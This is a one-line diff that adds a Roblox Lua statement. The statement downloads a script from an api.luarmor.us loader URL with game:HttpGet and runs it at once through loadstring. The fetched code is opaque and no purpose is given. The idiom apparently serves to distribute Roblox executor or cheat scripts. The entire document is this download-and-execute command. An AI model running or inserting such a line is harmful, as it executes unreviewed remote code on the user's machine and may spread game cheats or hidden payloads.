@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://api.luarmor.us/files/v4/loaders/30e5cb48260af4fbe26aa6f6fd5115be.lua"))()
